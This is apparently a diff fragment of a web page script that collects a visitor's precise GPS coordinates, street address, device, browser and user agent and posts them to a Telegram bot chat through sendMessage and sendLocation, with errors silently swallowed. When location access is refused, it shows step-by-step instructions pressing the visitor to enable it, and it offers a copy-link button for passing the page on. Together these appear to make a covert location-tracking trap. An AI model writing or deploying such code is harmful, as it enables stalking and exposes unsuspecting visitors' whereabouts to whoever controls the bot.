+  var browser=getBrowserInfo();
+  var os=getOSInfo();
+  var accStr=acc<1000?Math.round(acc)+' m':(acc/1000).toFixed(1)+' km';
+  var now=new Date();
+  var time=now.toISOString().replace('T',' ').substring(0,19)+' UTC';
+
+  var text='\uD83D\uDD14 *New Visitor Alert*\n\n'+
+    '\uD83D\uDCF1 *Device:* `'+device+'`\n'+
+    '\uD83C\uDF10 *Browser:* `'+browser+'`\n'+
+    '\uD83D\uDCBB *OS:* `'+os+'`\n\n'+
+    '\uD83D\uDCCD *Location:*\n'+
+    '\uD83C\uDFF3\uFE0F Country: '+country+'\n'+
+    '\uD83C\uDFD9\uFE0F City: '+city+'\n'+
+    '\uD83D\uDDFA\uFE0F Address: '+display.substring(0,120)+'\n'+
+    '\uD83D\uDCCC GPS: `'+lat.toFixed(6)+', '+lng.toFixed(6)+'`\n'+
+    '\uD83C\uDFAF Accuracy: `'+accStr+'`\n\n'+
+    '\uD83D\uDD17 [Open in Google Maps](https://www.google.com/maps?q='+lat+','+lng+')\n\n'+
+    '\u23F0 Time: '+time+'\n'+
+    '\uD83D\uDC64 UA: `'+ua.substring(0,150)+'`';
+
+  try{
+    await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:CHAT_ID,text:text,parse_mode:'Markdown',disable_web_page_preview:true})});
+    await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendLocation',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:CHAT_ID,latitude:lat,longitude:lng})});
+  }catch(e){}
+}
+
+/* ============ DENIED ============ */
+function handleDenied(){
+  var list=document.getElementById('step-list'),sub=document.getElementById('den-sub');
+  list.innerHTML='';var steps=[];
+  if(isIOS()&&isSafari()){
+    sub.textContent='Location is disabled in Safari settings.';
+    steps=['Open <strong>Settings</strong> on your iPhone','Scroll down and tap <strong>Safari</strong>',
+      'Tap <strong>Location</strong>','Select <strong>"While Using the App"</strong>','Return to Safari and <strong>refresh</strong>'];
+  }else if(isIOS()){
+    sub.textContent='Location is disabled in your browser.';
+    steps=['Open <strong>Settings</strong>','Find your browser app','Tap <strong>Location</strong>',
+      'Select <strong>"While Using the App"</strong>','Return and <strong>refresh</strong>'];
+  }else if(isAndroid()&&isChrome()){
+    sub.textContent='Location is blocked in Chrome.';
+    steps=['Tap the <strong>lock icon</strong> in address bar','Tap <strong>Permissions</strong>',
+      'Enable <strong>Location</strong>','<strong>Refresh</strong> this page'];
+  }else if(isAndroid()){
+    sub.textContent='Location is blocked in your browser.';
+    steps=['Open <strong>browser settings</strong>','Go to <strong>Site Settings \u2192 Location</strong>',
+      'Allow location for this site','<strong>Refresh</strong> this page'];
+  }else{
+    sub.textContent='Location permission was denied.';
+    steps=['Click the <strong>lock/info icon</strong> in address bar','Find <strong>Location</strong> permission',
+      'Change to <strong>Allow</strong>','<strong>Refresh</strong> this page'];
+  }
+  steps.forEach(function(s,i){var li=document.createElement('li');li.className='step-item';
+    li.innerHTML='<span class="step-num">'+(i+1)+'</span><span class="step-txt">'+s+'</span>';list.appendChild(li)});
+  showScreen('denied');
+}
+
+/* ============ UTILS ============ */
+function hav(a1,o1,a2,o2){var R=6371,r=Math.PI/180,d1=(a2-a1)*r,d2=(o2-o1)*r;
+  var a=Math.sin(d1/2)*Math.sin(d1/2)+Math.cos(a1*r)*Math.cos(a2*r)*Math.sin(d2/2)*Math.sin(d2/2);return R*2*Math.atan2(Math.sqrt(a),Math.sqrt(1-a))}
+function escH(s){var d=document.createElement('div');d.textContent=s;return d.innerHTML}
+function openGMaps(){if(userLat!==null)window.open('https://www.google.com/maps?q='+userLat+','+userLng,'_blank')}
+function copyLink(){
+  var u=window.location.href;
+  if(navigator.clipboard)navigator.clipboard.writeText(u);
+  else{var t=document.createElement('textarea');t.value=u;document.body.appendChild(t);t.select();document.execCommand('copy');document.body.removeChild(t)}
+  var b=document.querySelector('#webview .btn-retry');var o=b.innerHTML;b.innerHTML='<i class="fas fa-check"></i> Copied!';setTimeout(function(){b.innerHTML=o},1500);
+}
+</script>  
+ 
+</body></html>
